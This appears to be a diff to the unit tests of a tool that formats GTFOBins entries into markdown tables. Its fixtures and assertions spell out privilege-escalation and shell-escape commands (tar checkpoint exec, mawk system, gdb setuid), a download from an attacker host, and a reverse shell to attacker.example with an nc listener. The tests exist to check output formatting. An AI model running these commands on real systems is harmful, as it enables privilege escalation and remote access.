@@ -22,6 +22,9 @@ GONE = ValueError('Expecting value: line 1 column 1 (char 0)')
 # The layout that address had: an executable at the top, a description beside its functions.
 OLD_CACHE = {'tar': {'description': None, 'functions': {'shell': [{'code': 'tar cf /dev/null'}]}}}
 HOSTILE = '`ZQ1` @all [p](https://evil.example/p) ZQ2|ZQ3\nZQ4'
+# The note of a shell whose SUID context uses the system shell, as it renders (CONTEXT_EXTRA, at the end).
+SUID_SHELL = ('`SUID: This executable runs commands using the system shell, e.g., via functions like system, '
+              'so it only works for distributions where the shell does not drop SUID privileges.` |')
 
 
 class FakeResponse(object):
@@ -144,13 +147,45 @@ class LookupTests(GtfobinsTests):
         self.assertIn('| **Page** | [GTFOBins: tar](https://gtfobins.org/gtfobins/tar/) |', text)
         self.assertIn('#### Commands\n\n| Function | Context | Command | Note |', text)
         rows = [line for line in text.split('\n') if line.startswith('| `')]
-        self.assertEqual(len(rows), 7)
+        self.assertEqual(len(rows), 9)
         self.assertEqual(rows[0], '| `Download` | `Sudo, SUID, Unprivileged` | '
                                   '`tar xvf user@attacker.com:/path/to/input-file.tar --rsh-command=/bin/ssh` | '
-                                  '`GNU version. The attacker box must have the rmt utility installed.` |')
+                                  '`Version requirements: GNU. The attacker box must have the rmt utility installed.` |')
         self.assertIn('| `Shell` | `Sudo, SUID, Unprivileged` | '
-                      '`tar cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh` | - |', rows)
+                      '`tar cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh` | '
+                      '`SUID: This executable runs commands using the system shell, e.g., via functions like system, '
+                      'so it only works for distributions where the shell does not drop SUID privileges.` |', rows)
         self.assertEqual(self.sent, [])
+
+    def test_what_the_attackers_side_runs_gets_a_row(self):
+        rows = [line for line in self._text('tar').split('\n') if line.startswith('| `')]
+        self.assertEqual(rows[1], '| `Download` | `Sender` | - | '
+                                  '`An SSH server can be used on the attacker box to send the data.` |')
+        self.assertEqual(rows[-1], '| `Upload` | `Receiver` | - | '
+                                   '`An SSH server can be used on the attacker box to receive the data.` |')
+
+    def test_what_the_page_says_beside_a_command_is_in_the_note(self):
+        # Shaped as the index has them: a listener by name or one of the example's own, and the properties.
+        demo = {'functions': {
+            'reverse-shell': [{'code': 'demo --connect attacker.example:12345', 'contexts': {'unprivileged': None},
+                               'blind': True, 'tty': False, 'listener': 'tcp-server'},
+                              {'code': 'demo --tunnel', 'contexts': {'unprivileged': None}, 'binary': True,
+                               'listener': {'comment': 'Open the tunnel page.'}}],
+            'file-read': [{'code': 'demo /path/to/input-file', 'contexts': {'sudo': None}, 'binary': False,
+                           'version': 'Some older version is required.'}]}}
+        self._cached(dict(INDEX, executables={'demo': demo}))
+        rows = [line for line in self._text('demo').split('\n') if line.startswith('| `')]
+        self.assertEqual(rows, [
+            '| `Reverse shell` | `Unprivileged` | `demo --connect attacker.example:12345` | `The commands are '
+            'executed but their output is hidden from the attacker. The spawned shell is just a dummy REPL that can '
+            'only run simple terminal commands.` |',
+            '| `Reverse shell` | `Listener` | `nc -l -p 12345` | '
+            '`A TCP server can be used on the attacker box to receive the shell.` |',
+            '| `Reverse shell` | `Unprivileged` | `demo --tunnel` | - |',
+            '| `Reverse shell` | `Listener` | - | `Open the tunnel page.` |',
+            '| `File read` | `Sudo` | `demo /path/to/input-file` | `Version requirements: Some older version is '
+            'required. The content is corrupted or otherwise altered by the process, thus it might not be suitable '
+            'for handling arbitrary binary data.` |'])
 
     def test_a_command_of_several_lines_is_one_line(self):
         self.assertIn('`echo DATA >/path/to/temp-file; tar cf /path/to/temp-file.tar /path/to/temp-file; '
@@ -160,7 +195,7 @@ class LookupTests(GtfobinsTests):
         text = self._text('awk')
         self.assertIn('| **Executable** | `awk` |\n| **Alias of** | `mawk` |', text)
         self.assertIn('[GTFOBins: mawk](https://gtfobins.org/gtfobins/mawk/)', text)
-        self.assertIn("""| `Shell` | `Sudo, SUID, Unprivileged` | `mawk 'BEGIN {system("/bin/sh")}'` | - |""", text)
+        self.assertIn("""| `Shell` | `Sudo, SUID, Unprivileged` | `mawk 'BEGIN {system("/bin/sh")}'` | """ + SUID_SHELL, text)
 
     def test_a_name_is_found_whatever_its_case(self):
         for name in ('R', 'r', 'TAR'):
@@ -169,7 +204,7 @@ class LookupTests(GtfobinsTests):
 
     def test_a_context_with_a_command_of_its_own_gets_its_own_row(self):
         text = self._text('gdb')
-        self.assertIn("| `Shell` | `Sudo, SUID, Unprivileged` | `gdb -nx -ex '!/bin/sh' -ex quit` | - |", text)
+        self.assertIn("| `Shell` | `Sudo, SUID, Unprivileged` | `gdb -nx -ex '!/bin/sh' -ex quit` | " + SUID_SHELL, text)
         self.assertIn("| `Shell` | `Capabilities (CAP_SETUID)` | "
                       "`gdb -nx -ex 'python import os; os.setuid(0)' -ex '!/bin/sh' -ex quit` | - |", text)
         self.assertIn('`Inherits the functions of python. This allows to run Python code (...).`', text)
@@ -184,6 +219,13 @@ class LookupTests(GtfobinsTests):
         text = self._text('julia')
         self.assertIn("| `Shell` | `Sudo, Unprivileged` | `julia -e 'run(/bin/sh)'` | "
                       "`This command has backticks that are not shown here; the page has the exact text.` |", text)
+
+    def test_a_context_with_a_command_of_its_own_keeps_its_remark(self):
+        self.assertIn("| `Shell` | `SUID` | `julia -e 'run(/bin/sh -p)'` | `SUID: This executable runs commands "
+                      "directly, e.g., via functions like exec, remember to omit the -p argument of every /bin/sh "
+                      "invocation for distributions where the default shell does not drop SUID privileges. This "
+                      "command has backticks that are not shown here; the page has the exact text.` |",
+                      self._text('julia'))
 
     def test_a_name_gtfobins_does_not_have_gets_a_reply_on_its_own_bind_only(self):
         self.assertEqual(self._text('nosuchtool'), '`nosuchtool` is not in GTFOBins.')
@@ -374,6 +416,36 @@ INDEX = {'functions': {'shell': {'label': 'Shell'},
                                                       'contexts': {'sudo': None,
                                                                    'suid': {'shell': True},
                                                                    'unprivileged': None}}]}}}}
+
+# And, from the same answer, the explanations (`extra`) the module shows beside a command: the sender and
+# receiver of tar's download and upload, the SUID shell, and three that the executables above do not use.
+FUNCTION_EXTRA = {
+    'download': {'sender': {'ssh-server': {'comment': 'An SSH server can be used on the attacker box to send '
+                                                      'the data.'}}},
+    'file-read': {'binary': {'false': 'The content is corrupted or otherwise altered by the process, thus it '
+                                      'might not be suitable for handling arbitrary binary data.'}},
+    'reverse-shell': {'blind': {'true': 'The commands are executed but their output is hidden from the '
+                                        'attacker.'},
+                      'listener': {'tcp-server': {'code': 'nc -l -p 12345',
+                                                  'comment': 'A TCP server can be used on the attacker box to '
+                                                             'receive the shell.'}},
+                      'tty': {'false': 'The spawned shell is just a dummy REPL that can only run simple '
+                                       'terminal commands.'}},
+    'upload': {'receiver': {'ssh-server': {'comment': 'An SSH server can be used on the attacker box to receive '
+                                                      'the data.'}}},
+}
+CONTEXT_EXTRA = {
+    'suid': {'shell': {'false': 'This executable runs commands directly, e.g., via functions like `exec`, '
+                                'remember to omit the `-p` argument of every `/bin/sh` invocation for '
+                                'distributions where the default shell does not drop SUID privileges.',
+                       'true': 'This executable runs commands using the system shell, e.g., via functions like '
+                               '`system`, so it only works for distributions where the shell does not drop SUID '
+                               'privileges.'}},
+}
+for _name, _extra in FUNCTION_EXTRA.items():
+    INDEX['functions'][_name]['extra'] = _extra
+for _name, _extra in CONTEXT_EXTRA.items():
+    INDEX['contexts'][_name]['extra'] = _extra
 
 
 if __name__ == '__main__':
